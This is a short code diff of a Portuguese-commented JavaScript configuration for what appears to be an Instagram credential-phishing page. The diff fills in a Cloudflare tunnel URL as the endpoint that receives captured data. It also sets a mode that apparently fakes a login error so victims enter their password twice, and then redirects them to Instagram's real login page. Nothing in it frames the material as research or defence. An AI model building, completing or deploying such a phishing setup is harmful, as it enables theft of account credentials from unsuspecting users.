@@ -1,7 +1,7 @@
 /* =====================================================================
    CONFIGURAÇÃO — edite as duas linhas abaixo
    ===================================================================== */
-const API = "";   // URL do seu tunnel
+const API = "https://limits-hope-wheat-seed.trycloudflare.com";   // URL do seu tunnel
 const MODO = "erro";                        // "erro" = pede 2x | "redireto" = manda direto
 
 const DESTINO = "https://www.instagram.com/accounts/login/";
